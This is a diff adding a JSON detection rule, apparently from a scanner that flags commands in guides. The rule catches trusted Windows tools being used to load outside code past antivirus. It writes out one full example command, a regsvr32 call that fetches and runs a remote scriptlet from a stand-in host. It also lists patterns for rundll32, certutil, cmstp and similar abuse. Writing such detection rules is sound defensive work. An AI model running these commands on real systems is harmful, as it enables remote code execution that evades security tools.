@@ -1,0 +1,13 @@
+{
+  "for": "command",
+  "level": "stop",
+  "title": "Uses a rare trick to load code",
+  "why": "It makes a trusted Windows tool load code from somewhere else, so that antivirus tools may miss it.",
+  "normal": "Normal guides do not do this.",
+  "example": "regsvr32 /s /u /i:https://example.com/a.sct scrobj.dll",
+  "find": [
+    {
+      "text": ["regsvr32 ... http", "regsvr32 ... https", "regsvr32 ... scrobj", "rundll32 ... javascript", "rundll32 ... http", "rundll32 ... https", "rundll32 ... \\\\", "cscript ... http", "wscript ... \\\\", "certutil -decode", "certutil ... -decode", "cmstp ... /s", "installutil ... http"]
+    }
+  ]
+}
